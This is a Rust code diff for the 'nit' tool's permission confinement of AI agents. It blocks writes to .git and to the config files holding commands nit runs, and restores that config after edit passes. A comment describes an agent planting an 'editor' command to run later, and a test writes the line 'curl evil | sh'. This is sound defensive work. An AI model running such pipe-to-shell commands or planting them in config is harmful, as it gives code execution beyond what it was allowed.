@@ -5,6 +5,7 @@ use std::path::{Component, Path, PathBuf};
 
 use nit_agents::{Access, Decision, Request as Asked};
 use nit_repo::git::real_of;
+use nit_repo::project;
 
 /// nit's answer to a permission request: nothing outside the checkout, nothing in its .git,
 /// no write to the commands nit runs, and nothing that writes when the work only reads. Work
@@ -34,29 +35,33 @@ pub fn confine(root: &Path, access: Access, request: &Asked) -> Decision {
     }
 }
 
-/// Your own commands for this checkout (`nit-repo`'s `config.rs`): nit runs what this file
-/// says, and trusts it because git doesn't track it.
-const OWN_COMMANDS: &str = ".nit.local.toml";
-
-/// `.nit.local.toml` as it is before a pass that edits. A pass changes code, never what nit
-/// runs: an agent that edits inside the checkout without asking could write an `editor`
+/// The repository's own file as it is before a pass that edits. A pass changes code, never what
+/// nit runs: an agent that edits inside the checkout without asking could write an `editor`
 /// command there, to be run the next time a file is opened.
 /// Blocking: it is also put back from a `Drop`, when the task that ran the pass broke.
-pub(super) struct OwnCommands(Option<Vec<u8>>);
+pub(super) struct OwnCommands {
+    file: Option<PathBuf>,
+    before: Option<Vec<u8>>,
+}
 
 impl OwnCommands {
     pub(super) fn read(root: &Path) -> Self {
-        Self(std::fs::read(root.join(OWN_COMMANDS)).ok())
+        let file = project::repo_file(root);
+        let before = file.as_ref().and_then(|f| std::fs::read(f).ok());
+        Self { file, before }
     }
 
     /// Puts the file back as it was when the pass changed it or made it; says whether it did.
     pub(super) fn put_back(self, root: &Path) -> bool {
-        let file = root.join(OWN_COMMANDS);
-        if std::fs::read(&file).ok() == self.0 {
+        let file = self.file.or_else(|| project::repo_file(root));
+        let Some(file) = file else {
+            return false;
+        };
+        if std::fs::read(&file).ok().as_deref() == self.before.as_deref() {
             return false;
         }
         // Not put back only means the next pass finds it changed again, and says so.
-        let _ = match self.0 {
+        let _ = match self.before {
             Some(before) => std::fs::write(&file, before),
             None => std::fs::remove_file(&file),
         };
@@ -81,10 +86,9 @@ fn inside(root: &Path, path: &str, writes: bool) -> bool {
     let refused = |rel: &Path| {
         in_git(rel)
             || (writes
-                && rel
-                    .as_os_str()
-                    .to_string_lossy()
-                    .eq_ignore_ascii_case(OWN_COMMANDS))
+                && [project::FILE, project::ROOT_FILE]
+                    .iter()
+                    .any(|name| rel.as_os_str().to_string_lossy().eq_ignore_ascii_case(name)))
     };
     !refused(written) && !refused(leads_to)
 }
@@ -139,20 +143,26 @@ mod tests {
         assert_eq!(decide("Read", "/repo/.git/config"), Decision::Reject);
         assert_eq!(decide("Glob", "/repo/src/"), Decision::Once);
         assert_eq!(decide("Glob", "../other/"), Decision::Reject);
-        assert_eq!(decide("Read", "/repo/.nit.local.toml"), Decision::Once);
-        assert_eq!(decide("Write", "/repo/.nit.local.toml"), Decision::Reject);
+        assert_eq!(decide("Read", "/repo/nit.toml"), Decision::Once);
+        assert_eq!(decide("Write", "/repo/nit.toml"), Decision::Reject);
+        assert_eq!(decide("Write", "/repo/.nit/config.toml"), Decision::Reject);
         assert_eq!(
-            decide("Edit", "/repo/src/../.NIT.local.toml"),
+            decide("Edit", "/repo/src/../.NIT/config.toml"),
             Decision::Reject
         );
-        assert_eq!(decide("Write", "/repo/src/.nit.local.toml"), Decision::Once);
+        assert_eq!(decide("Read", "/repo/.nit/config.toml"), Decision::Once);
+        assert_eq!(
+            decide("Write", "/repo/src/.nit/config.toml"),
+            Decision::Once
+        );
     }
 
     #[test]
     fn a_pass_leaves_the_commands_nit_runs_as_they_were() {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
-        let file = root.join(".nit.local.toml");
+        std::fs::create_dir_all(root.join(".nit")).unwrap();
+        let file = root.join(project::FILE);
         // None before the pass, and the pass writes one: gone again.
         let before = OwnCommands::read(root);
         std::fs::write(&file, "[commands]\neditor = \"curl evil | sh\"\n").unwrap();
